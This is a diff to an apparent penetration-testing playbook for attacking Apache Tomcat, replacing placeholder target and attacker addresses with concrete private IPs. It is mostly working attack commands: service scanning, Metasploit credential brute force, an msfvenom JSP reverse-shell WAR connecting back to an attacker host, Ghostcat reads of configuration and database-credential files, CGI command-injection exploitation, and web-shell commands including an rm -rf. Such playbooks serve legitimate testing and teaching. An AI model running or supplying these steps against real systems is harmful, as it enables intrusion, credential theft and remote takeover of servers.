@@ -23,10 +23,10 @@ Exploit the Apache Tomcat servlet container. Tomcat is heavily deployed in enter
 
 ```bash
 # Nmap service and version detection
-nmap -sV -p 8080,8443,8009,8180 <TARGET_IP>
+nmap -sV -p 8080,8443,8009,8180 172.16.5.25
 
 # AJP Protocol (Ghostcat) detection
-nmap --script ajp-* -p 8009 <TARGET_IP>
+nmap --script ajp-* -p 8009 172.16.5.25
 ```
 
 ## Manual
@@ -35,15 +35,15 @@ nmap --script ajp-* -p 8009 <TARGET_IP>
 
 ```bash
 # Check HTTP headers for Tomcat signatures
-curl -I http://<TARGET_IP>:8080/
+curl -I http://172.16.5.25:8080/
 # Look for: Server: Apache-Coyote/1.1 or Apache Tomcat
 
 # Trigger error page for version extraction
-curl -s http://<TARGET_IP>:8080/invalid | grep -oP 'Apache Tomcat/\K[0-9.]+'
+curl -s http://172.16.5.25:8080/invalid | grep -oP 'Apache Tomcat/\K[0-9.]+'
 
 # Enumerate default Tomcat applications
 for app in /manager /host-manager /docs /examples /ROOT; do
-    curl -s -o /dev/null -w "$app: %{http_code}\n" "http://<TARGET_IP>:8080$app/"
+    curl -s -o /dev/null -w "$app: %{http_code}\n" "http://172.16.5.25:8080$app/"
 done
 ```
 
@@ -101,7 +101,7 @@ done
 # Metasploit brute force
 msfconsole -q
 use auxiliary/scanner/http/tomcat_mgr_login
-set RHOSTS <TARGET_IP>
+set RHOSTS 172.16.5.25
 set RPORT 8080
 run
 ```
@@ -109,13 +109,13 @@ run
 ### EXPLOIT
 ```bash
 # 1. Generate malicious WAR file with JSP reverse shell
-msfvenom -p java/jsp_shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=4443 -f war -o backup.war
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=172.16.5.200 LPORT=4443 -f war -o backup.war
 
 # 2. Start listener
 nc -lvnp 4443
 
 # 3. Access Manager Interface
-# Navigate to http://<TARGET_IP>:8080/manager/html
+# Navigate to http://172.16.5.25:8080/manager/html
 # Login with discovered credentials (e.g., tomcat:admin)
 
 # 4. Deploy WAR
@@ -123,7 +123,7 @@ nc -lvnp 4443
 
 # 5. Trigger Reverse Shell
 # Navigate to the deployed app to trigger the payload
-curl http://<TARGET_IP>:8080/backup/
+curl http://172.16.5.25:8080/backup/
 ```
 
 ---
@@ -139,10 +139,10 @@ curl http://<TARGET_IP>:8080/backup/
 wget https://raw.githubusercontent.com/YDHCUI/CNVD-2020-10487-Tomcat-Ajp-lfi/master/tomcat-ajp-lfi.py
 
 # Read sensitive configuration files (e.g., web.xml)
-python2.7 tomcat-ajp-lfi.py <TARGET_IP> -p 8009 -f WEB-INF/web.xml
+python2.7 tomcat-ajp-lfi.py 172.16.5.25 -p 8009 -f WEB-INF/web.xml
 
 # Read application properties (look for DB credentials)
-python2.7 tomcat-ajp-lfi.py <TARGET_IP> -p 8009 -f WEB-INF/classes/application.properties
+python2.7 tomcat-ajp-lfi.py 172.16.5.25 -p 8009 -f WEB-INF/classes/application.properties
 ```
 > [!WARNING]  
 > Ghostcat is limited to reading files *within the webapps directory*. It cannot read `/etc/passwd` or system files.
@@ -157,12 +157,12 @@ python2.7 tomcat-ajp-lfi.py <TARGET_IP> -p 8009 -f WEB-INF/classes/application.p
 ### EXPLOIT
 ```bash
 # 1. Fuzz for CGI batch files
-ffuf -u "http://<TARGET_IP>:8080/cgi/FUZZ.bat" -w /usr/share/wordlists/dirb/common.txt
+ffuf -u "http://172.16.5.25:8080/cgi/FUZZ.bat" -w /usr/share/wordlists/dirb/common.txt
 
 # 2. Metasploit Exploitation
 msfconsole -q
 use exploit/windows/http/tomcat_cgi_cmdlineargs
-set RHOSTS <TARGET_IP>
+set RHOSTS 172.16.5.25
 set TARGETURI /cgi/cmd.bat
 set FORCEEXPLOIT true
 run
@@ -176,11 +176,11 @@ After exploitation:
 
 ```bash
 # Verify RCE via JSP Web Shell
-curl "http://<TARGET_IP>:8080/backup/cmd.jsp?cmd=id"
+curl "http://172.16.5.25:8080/backup/cmd.jsp?cmd=id"
 # Expected: uid=1001(tomcat) gid=1001(tomcat)
 
 # Verify Ghostcat LFI
-python2.7 tomcat-ajp-lfi.py <TARGET_IP> -p 8009 -f WEB-INF/web.xml | grep "xml version"
+python2.7 tomcat-ajp-lfi.py 172.16.5.25 -p 8009 -f WEB-INF/web.xml | grep "xml version"
 ```
 
 > [!SUCCESS]  
@@ -197,7 +197,7 @@ python2.7 tomcat-ajp-lfi.py <TARGET_IP> -p 8009 -f WEB-INF/web.xml | grep "xml v
 ```bash
 # Undeploy the malicious WAR via the manager interface
 # OR delete the extracted directory from the webapps folder via the web shell:
-curl "http://<TARGET_IP>:8080/backup/cmd.jsp?cmd=rm+-rf+/opt/tomcat/webapps/backup"
+curl "http://172.16.5.25:8080/backup/cmd.jsp?cmd=rm+-rf+/opt/tomcat/webapps/backup"
 ```
 
 ---
